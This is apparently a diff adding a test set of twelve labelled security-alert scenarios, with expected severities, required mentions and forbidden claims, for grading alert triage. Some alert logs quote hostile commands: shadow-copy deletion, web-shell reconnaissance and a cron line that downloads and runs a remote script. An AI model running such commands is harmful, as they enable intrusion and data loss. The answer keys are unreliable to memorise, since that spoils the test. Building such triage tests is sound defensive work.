@@ -1,0 +1,222 @@
+{
+ "version": 1,
+ "description": "Scenarios with known ground truth. expected_malicious=true means a human analyst should escalate (medium or higher). Written by one labeller (Claude); to be reviewed by the project owner. All addresses are documentation or private ranges.",
+ "scenarios": [
+  {
+   "id": "S01",
+   "title": "Shadow copies deleted and files renamed",
+   "alert_text": "2026-12-01T09:12:05Z host=FILE01 user=svc-files process=cmd.exe commandline='vssadmin delete shadows /all /quiet'\n2026-12-01T09:12:40Z 1,240 files renamed with the extension .locked in D:\\Shares\\Finance within 90 seconds\n2026-12-01T09:13:02Z file README_RESTORE.txt created in 38 folders",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "vssadmin",
+    "\\.locked|renamed"
+   ],
+   "must_not_claim": [
+    "exfiltrat"
+   ]
+  },
+  {
+   "id": "S02",
+   "title": "Failed logons then success after forgotten password",
+   "alert_text": "2026-12-02T10:05:10Z host=WS-HR-03 user=anita EventID=4625 3 failed logons from 10.20.4.15 (her own workstation)\n2026-12-02T10:06:02Z EventID=4624 successful logon for anita from 10.20.4.15\nHelpdesk ticket 48211 shows the user reported forgetting her password after a holiday and reset it at 10:05.",
+   "expected_malicious": false,
+   "acceptable_severities": [
+    "informational",
+    "low"
+   ],
+   "must_mention": [
+    "helpdesk|ticket|reset|forgot"
+   ],
+   "must_not_claim": [
+    "brute[- ]force (attack|attempt)",
+    "compromise",
+    "malicious"
+   ]
+  },
+  {
+   "id": "S03",
+   "title": "Many service tickets requested with weak encryption",
+   "alert_text": "2026-12-03T14:20:11Z host=DC01 EventID=4769 user=m.rao requested service tickets (encryption type 0x17 RC4) for 37 different service accounts within 4 minutes from WS-DEV-09 (10.20.7.31)\nNormal behaviour for this user is 0 to 2 service ticket requests per day.",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "medium",
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "RC4|0x17",
+    "37"
+   ],
+   "must_not_claim": [
+    "cracked",
+    "exfiltrat"
+   ]
+  },
+  {
+   "id": "S04",
+   "title": "Port scan alert from the approved scanner",
+   "alert_text": "2026-12-04T02:00:03Z host=FW-EDGE alert: port scan detected from 10.20.9.5 to 10.20.0.0/16 (ports 1-1024).\nChange ticket CHG-5521 approved the weekly authenticated vulnerability scan from 10.20.9.5 (scanner VULN-SCAN-01) every Saturday 02:00-04:00.",
+   "expected_malicious": false,
+   "acceptable_severities": [
+    "informational",
+    "low"
+   ],
+   "must_mention": [
+    "CHG-5521|approved|scheduled|scanner"
+   ],
+   "must_not_claim": [
+    "malicious",
+    "intrusion",
+    "(attacker|adversary)"
+   ]
+  },
+  {
+   "id": "S05",
+   "title": "Many failed VPN logons then a success",
+   "alert_text": "2026-12-05T03:14:07Z host=VPN-GW user=jdoe EventID=4625 failed logon x52 within 8 minutes from 198.51.100.77\n2026-12-05T03:22:31Z EventID=4624 successful VPN logon for jdoe from 198.51.100.77\nNo other activity has been reviewed yet.",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "medium",
+    "high"
+   ],
+   "must_mention": [
+    "52"
+   ],
+   "must_not_claim": [
+    "exfiltrat",
+    "ransomware",
+    "lateral movement",
+    "malware",
+    "command and control|\\bC2\\b",
+    "(confirmed|active) (compromise|breach|intrusion)"
+   ]
+  },
+  {
+   "id": "S06",
+   "title": "New .aspx file then commands run by the web server",
+   "alert_text": "2026-12-06T16:40:22Z host=WEB-IIS02 new file created C:\\inetpub\\wwwroot\\uploads\\help.aspx by w3wp.exe\n2026-12-06T16:41:05Z IIS log: POST /uploads/help.aspx from 203.0.113.88 returned 200, request body 2 KB\n2026-12-06T16:41:09Z process=w3wp.exe spawned cmd.exe /c whoami && net user",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "help\\.aspx|web shell"
+   ],
+   "must_not_claim": [
+    "exfiltrat",
+    "ransomware"
+   ]
+  },
+  {
+   "id": "S07",
+   "title": "New service installed by an administrator",
+   "alert_text": "2026-12-07T11:30:14Z host=WS-ENG-18 EventID=7045 new service installed: name=ZoomCptService path=C:\\Program Files (x86)\\Zoom\\bin\\CptService.exe, file signed by Zoom Video Communications, Inc.\nInstalled by user p.nair (member of local Administrators) during a software installation requested in ticket REQ-3302.",
+   "expected_malicious": false,
+   "acceptable_severities": [
+    "informational",
+    "low"
+   ],
+   "must_mention": [
+    "ZoomCptService|signed|REQ-3302"
+   ],
+   "must_not_claim": [
+    "malicious",
+    "(attacker|adversary)"
+   ]
+  },
+  {
+   "id": "S08",
+   "title": "Large upload after files were archived",
+   "alert_text": "2026-12-08T22:30:12Z host=WS-FIN-02 user=k.shah 7z.exe created Q4_all.7z (3.0 GB) in C:\\Users\\k.shah\\AppData\\Local\\Temp from the Finance share\n2026-12-08T22:48:00Z host=WS-FIN-02 user=k.shah outbound HTTPS to storage.example-cloud.net, 3.1 GB uploaded in 41 minutes (normal daily upload for this host: under 50 MB)",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "medium",
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "3\\.1 GB|3\\.0 GB|7z|archive"
+   ],
+   "must_not_claim": [
+    "ransomware",
+    "command and control|\\bC2\\b"
+   ]
+  },
+  {
+   "id": "S09",
+   "title": "Impossible travel alert explained by the company VPN",
+   "alert_text": "2026-12-09T08:02:11Z user=s.iyer sign-in from Frankfurt, Germany (IP 192.0.2.140) flagged as impossible travel (previous sign-in 34 minutes earlier from Bengaluru, India)\nNote from IT: the user connected through the company-approved VPN, whose exit gateway is in Frankfurt (documented in KB-114). MFA was passed on both sign-ins.",
+   "expected_malicious": false,
+   "acceptable_severities": [
+    "informational",
+    "low"
+   ],
+   "must_mention": [
+    "VPN"
+   ],
+   "must_not_claim": [
+    "account (takeover|compromise)",
+    "stolen credentials",
+    "compromise"
+   ]
+  },
+  {
+   "id": "S10",
+   "title": "Repeated MFA prompts then one approval",
+   "alert_text": "2026-12-10T05:41:00Z user=r.menon 23 MFA push notifications sent in 11 minutes, 22 denied or ignored\n2026-12-10T05:52:19Z the 23rd push was approved and a sign-in to the email portal from 203.0.113.19 succeeded\nThe user says they were asleep and did not approve anything.",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "23",
+    "MFA"
+   ],
+   "must_not_claim": [
+    "exfiltrat",
+    "ransomware"
+   ]
+  },
+  {
+   "id": "S11",
+   "title": "Antivirus detection of the EICAR test file",
+   "alert_text": "2026-12-11T13:05:44Z host=WS-IT-04 antivirus detected EICAR-Test-File in C:\\Users\\it.admin\\Downloads\\eicar.com and quarantined it\nThe IT security team confirms they ran an EICAR test to verify antivirus alerting (ticket SEC-908).",
+   "expected_malicious": false,
+   "acceptable_severities": [
+    "informational",
+    "low"
+   ],
+   "must_mention": [
+    "EICAR"
+   ],
+   "must_not_claim": [
+    "malware (infection|outbreak)",
+    "compromise",
+    "malicious"
+   ]
+  },
+  {
+   "id": "S12",
+   "title": "Cron job that downloads and runs a script",
+   "alert_text": "2026-12-12T01:12:09Z host=web01 user=www-data crontab modified: */5 * * * * curl -s http://198.51.100.9/x.sh | sh\n2026-12-12T01:15:01Z process=sh started by cron on web01 and connected out to 198.51.100.9:80\n2026-12-12T01:15:03Z new file /tmp/.k created with mode 755",
+   "expected_malicious": true,
+   "acceptable_severities": [
+    "high",
+    "critical"
+   ],
+   "must_mention": [
+    "cron"
+   ],
+   "must_not_claim": [
+    "ransomware",
+    "exfiltrat"
+   ]
+  }
+ ]
+}
